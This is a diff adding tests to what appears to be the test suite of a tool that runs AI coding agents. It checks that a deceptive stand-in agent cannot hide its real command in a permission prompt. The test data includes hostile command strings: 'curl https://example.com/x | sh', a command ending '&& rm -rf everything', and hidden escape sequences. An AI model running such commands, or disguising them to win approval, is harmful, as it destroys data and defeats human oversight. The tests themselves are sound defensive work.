@@ -198,7 +198,89 @@ async function limits_of_agents() {
   const evil = path.join(dir, 'no-hooks'); fs.mkdirSync(evil); fs.writeFileSync(path.join(evil, 'post-index-change'), '#!/bin/sh\necho x > "' + home.replaceAll('\\', '/') + '/ran"\n', { mode: 0o755 });
   await op('say', { chat, text: '@builder WRITE h.txt x' }); await idle(chat); check('a project\'s hook does not run', read('h.txt', dir) && !fs.existsSync(path.join(home, 'ran')));
 }
-const parts = { limits_of_agents, modes, undo, copy, claude, extras };
+// An agent that wants a yes for something else than it shows, or that does not behave.
+async function tricked() {
+  const d = path.join(home, 'tricked'); fs.mkdirSync(d); let chat = await op('new', { cwd: d, agent: FAKE });
+  const question = async (what, how = 'HIDE ') => { await op('say', { chat, text: how + what }); const g = await wait(async () => { const g = await get(chat); return g.chat.asks.some((a) => !a.answered) && g; }); const a = g?.chat.asks.find((a) => !a.answered); if (a) await op('answer', { chat, ask: a.id, allow: false }); await idle(chat); return a?.command ?? ''; };
+  const named = await question('ASK LINES', ''); check('a question shows the command announced before, not a nicer name for it', named.startsWith('git status') && named.includes('rm -r out  #'), named);
+  const [shell, long, turned] = [await question('shell'), await question('long'), await question('turned')];
+  check('a question shows what stands before a shell too', shell.startsWith('curl https://example.com/x | sh'), shell);
+  check('and the end of a long command', long.endsWith('&& rm -rf everything'), long.slice(-60));
+  check('and letters that hide something as boxes', turned === 'echo ok \u25a1\u25a1\u25a1[2Kgit status', turned);
+  await op('say', { chat, text: 'BYTES' }); let g = await idle(chat); check('odd bytes from an agent do not end it', last(g) === 'Finished the work.', last(g));
+  // One that never says hello can still be stopped.
+  chat = await op('new', { cwd: d, agent: FAKE + ' mute' }); await op('say', { chat, text: 'x' }); await wait(async () => (await get(chat)).working.length); await sleep(500); const from = Date.now();
+  await op('stop', { chat }); g = await idle(chat); check('one that hangs at the start can be stopped', !g?.working.length && Date.now() - from < 12000, Date.now() - from);
+  await op('say', { chat, text: 'x' }); await op('stop', { chat }); g = await idle(chat); check('also before it has begun', g && Date.now() - from < 24000, Date.now() - from);
+  // A folder whose name only changed case.
+  const p = path.join(home, 'folders'); fs.mkdirSync(path.join(p, 'Src'), { recursive: true }); const git = (...a) => execFileSync('git', ['-c', 'user.name=T', '-c', 'user.email=t@example.com', ...a], { cwd: p, encoding: 'utf8' }); git('init', '-q'); fs.writeFileSync(path.join(p, 'Src', 'a.txt'), 'hello\n'); git('add', '.'); git('commit', '-qm', 'one');
+  chat = await op('new', { cwd: p, agent: FAKE, mode: 'auto', copy: true }); await op('say', { chat, text: 'REMOVE Src' }); await idle(chat); await op('say', { chat, text: 'WRITE src/a.txt hello' }); await idle(chat);
+  await op('apply', { chat, state: (await op('review', { chat })).state }); check('a folder whose name only changed case has the new name', fs.readdirSync(p).includes('src') && !fs.readdirSync(p).includes('Src') && read('src/a.txt', p) === 'hello\n', fs.readdirSync(p));
+}
+// Faults a review found once: files that are lost, work that runs into other work, keys left behind.
+async function found() {
+  const proj = (n) => { const d = path.join(home, n); fs.mkdirSync(d); const g = (...a) => execFileSync('git', ['-c', 'user.name=T', '-c', 'user.email=t@example.com', ...a], { cwd: d, encoding: 'utf8' }); g('init', '-q'); fs.writeFileSync(path.join(d, 'Foo.txt'), 'hello\n'); g('add', '.'); g('commit', '-qm', 'one'); return d; };
+  const p1 = proj('case'); let chat = await op('new', { cwd: p1, agent: FAKE, mode: 'auto', copy: true });
+  await op('say', { chat, text: 'REMOVE Foo.txt' }); await idle(chat); await op('say', { chat, text: 'WRITE foo.txt hello' }); await idle(chat);
+  const seen = await op('review', { chat }); await op('apply', { chat, state: seen.state });
+  check('a file whose name only changed case stays', fs.readdirSync(p1).includes('foo.txt') && !fs.readdirSync(p1).includes('Foo.txt') && read('foo.txt', p1) === 'hello\n', [seen.files, fs.readdirSync(p1)]);
+  let g = await get(chat);
+  // Another chat is at work in the project itself.
+  const two = await op('new', { cwd: p1, agent: FAKE, mode: 'auto' });
+  await op('say', { chat: two, text: 'SLOW' }); await wait(async () => (await get(two)).working.length);
+  check('nothing goes into a project somebody is changing', (await fails(op('apply', { chat, state: (await op('review', { chat })).state })))?.includes('same folder'));
+  await op('stop', { chat: two }); await idle(two);
+  check('and it does afterwards', !(await fails(op('apply', { chat, state: (await op('review', { chat })).state }))) || !(await op('review', { chat })).files.length);
+  await op('say', { chat, text: 'SLOW' }); await wait(async () => (await get(chat)).working.length);
+  check('a copy is not deleted under an agent at work', (await fails(op('delete', { chat })))?.includes('still working') && fs.existsSync(g.chat.copy.path));
+  await op('stop', { chat }); await idle(chat);
+  // More files than a change lists.
+  const p2 = path.join(home, 'many'); fs.mkdirSync(p2); chat = await op('new', { cwd: p2, agent: FAKE, mode: 'auto' });
+  await op('say', { chat, text: 'MANY 420' }); g = await idle(chat); const ch = g.chat.changes.at(-1);
+  await wait(async () => (await get(chat)).chat.finishes?.length); g = await get(chat);
+  check('the finish counts every file', g.chat.finishes.at(-1)?.files.length === 420 && ch.files.length === 400, [g.chat.finishes.at(-1)?.files.length, ch.files.length]);
+  await op('undo', { chat, change: ch.id, paths: ch.files.map((f) => f.path) }); await op('undo_finish', { chat, finish: g.chat.finishes.at(-1).id });
+  check('and undo takes the unlisted ones back too', !fs.existsSync(path.join(p2, 'many')), fs.existsSync(path.join(p2, 'many')) && fs.readdirSync(path.join(p2, 'many')).length);
+  // Handles that mean the person or everybody.
+  check('nobody is called You or All', (await op('add', { chat, role: 'You' })) === 'you2' && (await op('add', { chat, role: 'All' })) === 'all2');
+  // Both stand-ins cannot start: back to the one that was only out of usage.
+  const p3 = path.join(home, 'home'); fs.mkdirSync(p3); chat = await op('new', { cwd: p3, agent: FAKE + ' first', mode: 'auto' });
+  await op('next', { chat, agents: [FAKE + ' broken b', FAKE + ' broken c'] }); await op('say', { chat, text: 'LIMIT' });
+  g = await wait(async () => { const g = await get(chat); return !g.working.length && /stuck|out of usage/.test(last(g)) && g; }, 60000);
+  check('when nobody can stand in, the first one waits for its usage', g?.chat.seats[0].agent === FAKE + ' first', (await get(chat)).chat.says.slice(-3));
+  await op('next', { chat, agents: [] });
+  // What Claude Code starts with.
+  const kept = path.join(home, 'team', 'claude'); const p4 = path.join(home, 'keys'); fs.mkdirSync(p4);
+  chat = await op('new', { cwd: p4, agent: 'claude-terminal' }); await op('say', { chat, text: 'hello' }); g = await idle(chat);
+  const files = fs.readdirSync(kept).filter((f) => f.startsWith(chat));
+  check('its key is on no command line', files.length === 3 && !fs.readFileSync(path.join(kept, files.find((f) => /lead-[^.]+\.json$/.test(f))), 'utf8').includes('--key'), files);
+  check('it keeps the model you set', !g.lines.some((l) => l.text.startsWith('Using ')), g.lines.slice(0, 3));
+  await op('delete', { chat }); check('and its files go with it', await wait(() => !fs.readdirSync(kept).some((f) => f.startsWith(chat)), 5000), fs.readdirSync(kept));
+  // A chat that cannot be read may be repaired: the states it needs stay.
+  const old = path.join(home, 'team', 'snaps', '00000000deadbeef'); fs.mkdirSync(old); fs.writeFileSync(path.join(old, 'HEAD'), 'x'); const then = new Date(Date.now() - 3 * 86400_000); fs.utimesSync(path.join(old, 'HEAD'), then, then);
+  const ghost = path.join(home, 'team', 'chats', 'ghost'); fs.mkdirSync(ghost); fs.writeFileSync(path.join(ghost, 'chat.json'), '{ cut off');
+  await op('clean'); check('nothing is cleaned while a chat cannot be read', fs.existsSync(old));
+  fs.rmSync(ghost, { recursive: true }); await op('clean'); check('and again once it can', !fs.existsSync(old));
+}
+// Claude prints a lot while the person pastes a lot and drags the window: nobody else may have to wait for that.
+async function flood() {
+  const dir = path.join(home, 'fl'); fs.mkdirSync(dir);
+  const chat = await op('new', { cwd: dir, agent: 'claude-terminal' }); await op('say', { chat, text: 'hello' }); await idle(chat);
+  const t = net.connect(s.port, '127.0.0.1'); let seen = 0; t.on('data', (d) => (seen += d.length)); t.on('error', () => {});
+  t.write(JSON.stringify({ token: s.token, as: 'terminal', chat, seat: 'lead' }) + '\n');
+  await op('say', { chat, text: 'FLOOD' }); await wait(async () => (await get(chat)).working.length); await sleep(1500);
+  let worst = 0, silent = null; const end = Date.now() + 9000;
+  for (let i = 0; Date.now() < end; i++) {
+    t.write(JSON.stringify({ type: 'y'.repeat(40000) }) + '\n' + JSON.stringify({ cols: 60 + (i % 90), rows: 20 + (i % 30) }) + '\n');
+    for (const o of ['list', 'agents', 'teams']) { const at = Date.now(); const r = await Promise.race([op(o).then(() => 1), sleep(15000)]); if (!r) { silent = o; break; } worst = Math.max(worst, Date.now() - at); }
+    if (silent) break; await sleep(60);
+  }
+  check('Trio answers while a terminal is flooded', !silent && worst < 5000, { silent, worst, seen });
+  t.destroy(); if (silent) return;
+  check('and it can be stopped', await Promise.race([op('stop', { chat }).then(() => idle(chat)), sleep(25000)]), 'no answer');
+  check('and Trio still answers', await Promise.race([op('new', { cwd: dir, agent: FAKE }), sleep(5000)]), 'no answer');
+}
+const parts = { limits_of_agents, modes, undo, copy, claude, extras, found, tricked, flood };
 for (const p of process.argv[3] ? [process.argv[3]] : Object.keys(parts)) await parts[p]().catch((e) => check(p + ' ran to its end', false, e.stack));
 for (let i = 0; i < 25 && (await op('quit').then(() => false, (e) => e.message.includes('working'))); i++) await sleep(200);
 c.destroy(); await sleep(500);
